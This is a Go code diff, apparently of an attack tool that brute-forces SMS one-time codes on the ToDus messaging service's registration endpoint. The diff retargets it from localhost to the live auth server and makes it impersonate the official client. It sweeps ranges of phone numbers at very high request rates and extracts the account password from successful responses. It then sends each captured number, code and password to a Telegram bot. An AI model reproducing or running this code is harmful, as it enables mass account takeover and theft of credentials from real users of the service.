@@ -3,17 +3,20 @@ package main
 import (
 	"bytes"
 	"context"
+	"crypto/rand"
 	"encoding/json"
 	"errors"
 	"flag"
 	"fmt"
 	"io"
-	"math/rand"
+	"math/big"
 	"net"
 	"net/http"
 	"os"
 	"os/signal"
+	"regexp"
 	"runtime"
+	"strings"
 	"sync"
 	"sync/atomic"
 	"syscall"
@@ -21,25 +24,25 @@ import (
 )
 
 var (
-	flagStart     = flag.Int64("start", 1879030000, "phone start")
-	flagEnd       = flag.Int64("end", 1879030099, "phone end (inclusive)")
-	flagRate      = flag.Int("rate", 500000, "requests per second")
-	flagParallel  = flag.Int("parallel", 100, "phones in parallel")
-	flagWorkers   = flag.Int("workers", 10, "OTP workers per phone")
-	flagOTPMax    = flag.Int("otp-max", 1_000_000, "OTP space size")
-	flagCTTTL     = flag.Duration("ct-ttl", 300*time.Second, "ct TTL (0 = no expiry)")
-	flagResults   = flag.String("results", "resultados.ndjson", "results file")
-	flagState     = flag.String("state", "estado.json", "state file")
-	flagAuth      = flag.String("auth", "http://localhost:3030", "auth base URL")
-	flagTimeout   = flag.Int("timeout-secs", 5, "HTTP timeout per request")
-	flagMaxRetry  = flag.Int("max-retries", 3, "max retries per code")
-	flagTGToken   = flag.String("tg-token", "", "Telegram bot token")
-	flagTGChatID  = flag.String("tg-chat-id", "", "Telegram chat ID")
+	flagStart    = flag.Int64("start", 5350321301, "phone start")
+	flagEnd      = flag.Int64("end", 5350321399, "phone end (inclusive)")
+	flagRate     = flag.Int("rate", 500000, "requests per second")
+	flagParallel = flag.Int("parallel", 100, "phones in parallel")
+	flagWorkers  = flag.Int("workers", 10, "OTP workers per phone")
+	flagOTPMax   = flag.Int("otp-max", 1_000_000, "OTP space size")
+	flagCTTTL    = flag.Duration("ct-ttl", 300*time.Second, "ct TTL (0 = no expiry)")
+	flagResults  = flag.String("results", "resultados.ndjson", "results file")
+	flagState    = flag.String("state", "estado.json", "state file")
+	flagAuth     = flag.String("auth", "https://auth.todus.cu", "auth base URL")
+	flagTimeout  = flag.Int("timeout-secs", 5, "HTTP timeout per request")
+	flagMaxRetry = flag.Int("max-retries", 2, "max retries per code")
+	flagTGToken  = flag.String("tg-token", "", "Telegram bot token")
+	flagTGChatID = flag.String("tg-chat-id", "", "Telegram chat ID")
 )
 
 const (
 	version = "21846"
-	ua      = "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+	ua      = "ToDus 2.1.1 Auth"
 )
 
 // ===================== PROTOBUF =====================
@@ -70,76 +73,17 @@ func encStr(field int, s string) []byte {
 	return out
 }
 
-func decMsg(data []byte) (map[int][][]byte, error) {
-	fields := make(map[int][][]byte, 4)
-	pos := 0
-	for pos < len(data) {
-		var tag uint64
-		var shift uint
-		for {
-			if pos >= len(data) {
-				return nil, errors.New("truncated tag")
-			}
-			b := data[pos]
-			pos++
-			tag |= uint64(b&0x7F) << shift
-			if b&0x80 == 0 {
-				break
-			}
-			shift += 7
-		}
-		fn := int(tag >> 3)
-		wt := int(tag & 7)
-		var val []byte
-		switch wt {
-		case 0:
-			var v uint64
-			shift = 0
-			for {
-				if pos >= len(data) {
-					return nil, errors.New("truncated varint")
-				}
-				b := data[pos]
-				pos++
-				v |= uint64(b&0x7F) << shift
-				if b&0x80 == 0 {
-					break
-				}
-				shift += 7
-			}
-			val = encVarint(v)
-		case 2:
-			var ln uint64
-			shift = 0
-			for {
-				if pos >= len(data) {
-					return nil, errors.New("truncated len")
-				}
-				b := data[pos]
-				pos++
-				ln |= uint64(b&0x7F) << shift
-				if b&0x80 == 0 {
-					break
-				}
-				shift += 7
-			}
-			if pos+int(ln) > len(data) {
-				return nil, errors.New("truncated payload")
-			}
-			val = data[pos : pos+int(ln)]
-			pos += int(ln)
-		default:
-			return nil, fmt.Errorf("wt %d", wt)
-		}
-		fields[fn] = append(fields[fn], val)
+// ===================== TOKEN 150 BYTES =====================
+
+const tokenChars = "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789"
+
+func generateToken(n int) string {
+	b := make([]byte, n)
+	for i := range b {
+		idx, _ := rand.Int(rand.Reader, big.NewInt(int64(len(tokenChars))))
+		b[i] = tokenChars[idx.Int64()]
 	}
-	return fields, nil
-}
-
-// ===================== POOLS =====================
-
-var bufPool = sync.Pool{
-	New: func() any { return bytes.NewBuffer(make([]byte, 0, 256)) },
+	return string(b)
 }
 
 // ===================== HTTP =====================
@@ -163,11 +107,12 @@ func buildClient(conns int) *http.Client {
 
 func setHeaders(req *http.Request) {
 	req.Header.Set("Content-Type", "application/octet-stream")
-	req.Header.Set("X-Requested-With", "XMLHttpRequest")
 	req.Header.Set("Origin", "https://web.todus.cu")
 	req.Header.Set("Referer", "https://web.todus.cu")
 	req.Header.Set("User-Agent", ua)
 }
+
+// ===================== OUTCOMES =====================
 
 type outcome int
 
@@ -185,34 +130,105 @@ type OTPResult struct {
 	ToDusID string `json:"toDusId,omitempty"`
 }
 
+// ===================== EXTRACT PASSWD =====================
+
+var reHex96 = regexp.MustCompile(`[a-f0-9]{96}`)
+var reJWT = regexp.MustCompile(`eyJ[a-zA-Z0-9_-]+\.[a-zA-Z0-9_-]+\.[a-zA-Z0-9_-]+`)
+
+// extractPasswd extrae el passwd de la respuesta del register.
+// ToDus real devuelve texto plano con el passwd de 96 chars.
+// El mock puede devolver JSON o protobuf.
+func extractPasswd(raw []byte) string {
+	// 1) JSON: {"passwd":"..."} o {"password":"..."}
+	var j map[string]any
+	if json.Unmarshal(raw, &j) == nil {
+		for _, k := range []string{"passwd", "password", "token", "secret"} {
+			if v, ok := j[k].(string); ok && len(v) >= 32 {
+				return v
+			}
+		}
+	}
+
+	// 2) backtick: `passwd`
+	if idx := bytes.Index(raw, []byte("`")); idx >= 0 && idx+1+96 <= len(raw) {
+		return string(raw[idx+1 : idx+1+96])
+	}
+
+	// 3) JWT
+	if m := reJWT.Find(raw); m != nil {
+		return string(m)
+	}
+
+	// 4) hex 96 chars
+	if m := reHex96.Find(raw); m != nil {
+		return string(m)
+	}
+
+	// 5) texto plano: bytes 5-166 (como ToDus real)
+	if len(raw) >= 166 {
+		s := string(raw[5:166])
+		if isPrintable(s) {
+			return s
+		}
+	}
+
+	// 6) si todo el body es imprimible y >= 32 chars, usarlo
+	if len(raw) >= 32 && isPrintable(string(raw)) {
+		return string(raw)
+	}
+
+	return ""
+}
+
+func isPrintable(s string) bool {
+	for _, r := range s {
+		if r < 0x20 || r > 0x7E {
+			return false
+		}
+	}
+	return true
+}
+
+// ===================== RESERVE =====================
+
+func reserve(ctx context.Context, client *http.Client, phone, ct string) (int, []byte, error) {
+	body := encStr(1, phone)
+	body = append(body, encStr(2, ct)...)
+
+	req, err := http.NewRequestWithContext(ctx, "POST",
+		*flagAuth+"/v2/auth/users.reserve", bytes.NewReader(body))
+	if err != nil {
+		return 0, nil, err
+	}
+	setHeaders(req)
+
+	resp, err := client.Do(req)
+	if err != nil {
+		return 0, nil, err
+	}
+	defer resp.Body.Close()
+	raw, _ := io.ReadAll(resp.Body)
+	return resp.StatusCode, raw, nil
+}
+
+// ===================== REGISTER =====================
+
 func attemptRegister(ctx context.Context, client *http.Client,
 	phone, ct string, code int) (outcome, *OTPResult, []byte, error) {
 
-	buf := bufPool.Get().(*bytes.Buffer)
-	buf.Reset()
-	buf.Write(encStr(1, phone))
-	buf.Write(encStr(2, ct))
-	var codeBuf [6]byte
-	c := code
-	for i := 5; i >= 0; i-- {
-		codeBuf[i] = byte('0' + c%10)
-		c /= 10
-	}
-	buf.Write(encVarint(3<<3 | 2))
-	buf.Write(encVarint(6))
-	buf.Write(codeBuf[:])
-	body := buf.Bytes()
+	body := encStr(1, phone)
+	body = append(body, encStr(2, ct)...)
+	codeStr := fmt.Sprintf("%06d", code)
+	body = append(body, encStr(3, codeStr)...)
 
 	req, err := http.NewRequestWithContext(ctx, "POST",
 		*flagAuth+"/v2/auth/users.register", bytes.NewReader(body))
 	if err != nil {
-		bufPool.Put(buf)
 		return outTransient, nil, nil, err
 	}
 	setHeaders(req)
 
 	resp, err := client.Do(req)
-	bufPool.Put(buf)
 	if err != nil {
 		return outTransient, nil, nil, err
 	}
@@ -224,31 +240,35 @@ func attemptRegister(ctx context.Context, client *http.Client,
 
 	switch {
 	case resp.StatusCode == 200:
-		f, err := decMsg(raw)
-		if err != nil {
-			return outTransient, nil, raw, err
-		}
-		if _, ok := f[1]; !ok {
+		passwd := extractPasswd(raw)
+		if passwd == "" {
 			return outInvalid, nil, raw, nil
 		}
-		res := &OTPResult{
+		return outFound, &OTPResult{
 			Phone:  phone,
-			Code:   fmt.Sprintf("%06d", code),
-			Passwd: string(f[1][0]),
-		}
-		if sub, ok := f[2]; ok && len(sub) > 0 {
-			if sf, err := decMsg(sub[0]); err == nil {
-				if v, ok := sf[1]; ok && len(v) > 0 {
-					res.Alias = string(v[0])
-				}
-				if v, ok := sf[6]; ok && len(v) > 0 {
-					res.ToDusID = string(v[0])
-				}
-			}
-		}
-		return outFound, res, raw, nil
+			Code:   codeStr,
+			Passwd: passwd,
+		}, raw, nil
 
-	case resp.StatusCode >= 500 || resp.StatusCode == 429 || resp.StatusCode == 408 || resp.StatusCode == 409:
+	case resp.StatusCode == 404:
+		// 404 con JSON {"error":"sms-code-mismatch"} = código incorrecto
+		// 404 con "404 page not found" = ruta no existe (transitorio)
+		if bytes.Contains(raw, []byte("sms-code-mismatch")) ||
+			bytes.Contains(raw, []byte("invalid-code")) ||
+			bytes.Contains(raw, []byte("invalid-ct")) {
+			return outInvalid, nil, raw, nil
+		}
+		return outTransient, nil, raw, fmt.Errorf("HTTP 404: %s", truncate(string(raw), 100))
+
+	case resp.StatusCode == 400:
+		// 400 con sms-code-mismatch = código incorrecto
+		if bytes.Contains(raw, []byte("sms-code-mismatch")) ||
+			bytes.Contains(raw, []byte("invalid-code")) {
+			return outInvalid, nil, raw, nil
+		}
+		return outInvalid, nil, raw, nil
+
+	case resp.StatusCode >= 500 || resp.StatusCode == 429 || resp.StatusCode == 408:
 		return outTransient, nil, raw, fmt.Errorf("HTTP %d", resp.StatusCode)
 
 	default:
@@ -256,156 +276,34 @@ func attemptRegister(ctx context.Context, client *http.Client,
 	}
 }
 
-func reserve(ctx context.Context, client *http.Client, phone, ct string) (int, []byte, error) {
-	buf := bufPool.Get().(*bytes.Buffer)
-	buf.Reset()
-	buf.Write(encStr(1, phone))
-	buf.Write(encStr(2, ct))
-	body := buf.Bytes()
+// ===================== GET TOKEN (4 campos) =====================
+
+func getToken(ctx context.Context, client *http.Client, phone, passwd string) (string, error) {
+	body := encStr(1, phone)
+	body = append(body, encStr(2, passwd)...)
+	body = append(body, encStr(3, generateToken(150))...)
+	body = append(body, encStr(4, version)...)
 
 	req, err := http.NewRequestWithContext(ctx, "POST",
-		*flagAuth+"/v2/auth/users.reserve", bytes.NewReader(body))
+		*flagAuth+"/v2/auth/token", bytes.NewReader(body))
 	if err != nil {
-		bufPool.Put(buf)
-		return 0, nil, err
+		return "", err
 	}
 	setHeaders(req)
+
 	resp, err := client.Do(req)
-	bufPool.Put(buf)
 	if err != nil {
-		return 0, nil, err
+		return "", err
 	}
 	defer resp.Body.Close()
 	raw, _ := io.ReadAll(resp.Body)
-	return resp.StatusCode, raw, nil
-}
-
-// ===================== TELEGRAM =====================
-
-type telegramBot struct {
-	token  string
-	chatID string
-	client *http.Client
-}
-
-func newTelegramBot(token, chatID string) *telegramBot {
-	if token == "" || chatID == "" {
-		return nil
-	}
-	return &telegramBot{
-		token:  token,
-		chatID: chatID,
-		client: &http.Client{Timeout: 10 * time.Second},
-	}
-}
-
-func (tb *telegramBot) notify(text string) {
-	if tb == nil {
-		return
-	}
-	payload := map[string]any{
-		"chat_id":                  tb.chatID,
-		"text":                     text,
-		"parse_mode":               "HTML",
-		"disable_web_page_preview": true,
-	}
-	b, _ := json.Marshal(payload)
-	url := fmt.Sprintf("https://api.telegram.org/bot%s/sendMessage", tb.token)
-	resp, err := tb.client.Post(url, "application/json", bytes.NewReader(b))
-	if err != nil {
-		fmt.Printf("[!] telegram err: %v\n", err)
-		return
-	}
-	defer resp.Body.Close()
 	if resp.StatusCode != 200 {
-		body, _ := io.ReadAll(resp.Body)
-		fmt.Printf("[!] telegram HTTP %d: %s\n", resp.StatusCode, truncate(string(body), 200))
+		return "", fmt.Errorf("token HTTP %d: %s", resp.StatusCode, truncate(string(raw), 120))
 	}
-}
-
-func formatRegistrationMessage(r *OTPResult, raw []byte) string {
-	hex := hexEncode(raw)
-	b64 := base64Encode(raw)
-	return fmt.Sprintf(
-		"<b>✓ Registro exitoso</b>\n"+
-			"<b>Número:</b> <code>%s</code>\n"+
-			"<b>OTP:</b> <code>%s</code>\n"+
-			"<b>Passwd:</b> <code>%s</code>\n"+
-			"<b>Alias:</b> <code>%s</code>\n"+
-			"<b>toDusId:</b> <code>%s</code>\n"+
-			"<b>Respuesta cruda (hex):</b>\n<code>%s</code>\n"+
-			"<b>Respuesta cruda (b64):</b>\n<code>%s</code>",
-		htmlEscape(r.Phone), htmlEscape(r.Code), htmlEscape(r.Passwd),
-		htmlEscape(r.Alias), htmlEscape(r.ToDusID),
-		htmlEscape(hex), htmlEscape(b64),
-	)
-}
-
-func htmlEscape(s string) string {
-	s = replaceAll(s, "&", "&amp;")
-	s = replaceAll(s, "<", "&lt;")
-	s = replaceAll(s, ">", "&gt;")
-	return s
-}
-
-func replaceAll(s, old, new string) string {
-	out := ""
-	for {
-		i := indexOf(s, old)
-		if i < 0 {
-			return out + s
-		}
-		out += s[:i] + new
-		s = s[i+len(old):]
+	if m := reJWT.Find(raw); m != nil {
+		return string(m), nil
 	}
-}
-
-func indexOf(s, sub string) int {
-	for i := 0; i+len(sub) <= len(s); i++ {
-		if s[i:i+len(sub)] == sub {
-			return i
-		}
-	}
-	return -1
-}
-
-func hexEncode(data []byte) string {
-	const hex = "0123456789abcdef"
-	out := make([]byte, len(data)*2)
-	for i, b := range data {
-		out[i*2] = hex[b>>4]
-		out[i*2+1] = hex[b&0x0F]
-	}
-	return string(out)
-}
-
-func base64Encode(data []byte) string {
-	const chars = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"
-	var out []byte
-	for i := 0; i < len(data); i += 3 {
-		var b0, b1, b2 byte
-		b0 = data[i]
-		if i+1 < len(data) {
-			b1 = data[i+1]
-		}
-		if i+2 < len(data) {
-			b2 = data[i+2]
-		}
-		n := uint32(b0)<<16 | uint32(b1)<<8 | uint32(b2)
-		out = append(out, chars[(n>>18)&0x3F])
-		out = append(out, chars[(n>>12)&0x3F])
-		if i+1 < len(data) {
-			out = append(out, chars[(n>>6)&0x3F])
-		} else {
-			out = append(out, '=')
-		}
-		if i+2 < len(data) {
-			out = append(out, chars[n&0x3F])
-		} else {
-			out = append(out, '=')
-		}
-	}
-	return string(out)
+	return strings.TrimSpace(string(raw)), nil
 }
 
 // ===================== RATE LIMITER =====================
@@ -418,7 +316,6 @@ type tokenBucket struct {
 }
 
 func newTokenBucket(rate int) *tokenBucket {
-	// tick 10ms → burst = rate/100 tokens por tick
 	burstPerTick := rate / 100
 	if burstPerTick < 1 {
 		burstPerTick = 1
@@ -465,6 +362,73 @@ func (tb *tokenBucket) Take(ctx context.Context) bool {
 func (tb *tokenBucket) Stop() {
 	close(tb.stopCh)
 	tb.wg.Wait()
+}
+
+// ===================== TELEGRAM =====================
+
+type telegramBot struct {
+	token  string
+	chatID string
+	client *http.Client
+}
+
+func newTelegramBot(token, chatID string) *telegramBot {
+	if token == "" || chatID == "" {
+		return nil
+	}
+	return &telegramBot{
+		token:  token,
+		chatID: chatID,
+		client: &http.Client{Timeout: 10 * time.Second},
+	}
+}
+
+func (tb *telegramBot) notify(text string) {
+	if tb == nil {
+		return
+	}
+	payload := map[string]any{
+		"chat_id":                  tb.chatID,
+		"text":                     text,
+		"parse_mode":               "HTML",
+		"disable_web_page_preview": true,
+	}
+	b, _ := json.Marshal(payload)
+	url := fmt.Sprintf("https://api.telegram.org/bot%s/sendMessage", tb.token)
+	resp, err := tb.client.Post(url, "application/json", bytes.NewReader(b))
+	if err != nil {
+		return
+	}
+	defer resp.Body.Close()
+}
+
+func formatMessage(r *OTPResult, raw []byte) string {
+	hex := hexEncode(raw)
+	return fmt.Sprintf(
+		"<b>✓ Registro exitoso</b>\n"+
+			"<b>Número:</b> <code>%s</code>\n"+
+			"<b>OTP:</b> <code>%s</code>\n"+
+			"<b>Passwd:</b> <code>%s</code>\n"+
+			"<b>Respuesta cruda (hex):</b>\n<code>%s</code>",
+		htmlEscape(r.Phone), htmlEscape(r.Code), htmlEscape(r.Passwd), htmlEscape(hex),
+	)
+}
+
+func htmlEscape(s string) string {
+	s = strings.ReplaceAll(s, "&", "&amp;")
+	s = strings.ReplaceAll(s, "<", "&lt;")
+	s = strings.ReplaceAll(s, ">", "&gt;")
+	return s
+}
+
+func hexEncode(data []byte) string {
+	const hex = "0123456789abcdef"
+	out := make([]byte, len(data)*2)
+	for i, b := range data {
+		out[i*2] = hex[b>>4]
+		out[i*2+1] = hex[b&0x0F]
+	}
+	return string(out)
 }
 
 // ===================== STATE =====================
@@ -517,7 +481,7 @@ func processPhone(ctx context.Context, client *http.Client,
 		if !tb.Take(ctx) {
 			return
 		}
-		ct := fmt.Sprintf("%d-%d", time.Now().UnixNano(), rand.Int63())
+		ct := generateToken(150)
 		code, raw, err := reserve(ctx, client, phone, ct)
 		if err != nil || code != 200 {
 			fmt.Printf("[!] reserve %s: code=%d err=%v body=%s\n",
@@ -568,7 +532,7 @@ func processPhone(ctx context.Context, client *http.Client,
 					phone, code, res.Passwd)
 				_ = writer.Write(res)
 				if tg != nil {
-					go tg.notify(formatRegistrationMessage(res, raw))
+					go tg.notify(formatMessage(res, raw))
 				}
 				return
 
@@ -585,7 +549,7 @@ func processPhone(ctx context.Context, client *http.Client,
 							phone, code, res2.Passwd)
 						_ = writer.Write(res2)
 						if tg != nil {
-							go tg.notify(formatRegistrationMessage(res2, raw2))
+							go tg.notify(formatMessage(res2, raw2))
 						}
 						return
 					}
@@ -660,6 +624,7 @@ func main() {
 	fmt.Printf("[*] Paralelismo: %d números × %d workers = %d gorutinas\n",
 		*flagParallel, *flagWorkers, *flagParallel * *flagWorkers)
 	fmt.Printf("[*] Rate total: %d req/s\n", *flagRate)
+	fmt.Printf("[*] Auth: %s\n", *flagAuth)
 	if total == 0 {
 		fmt.Println("[*] Nada que hacer.")
 		return
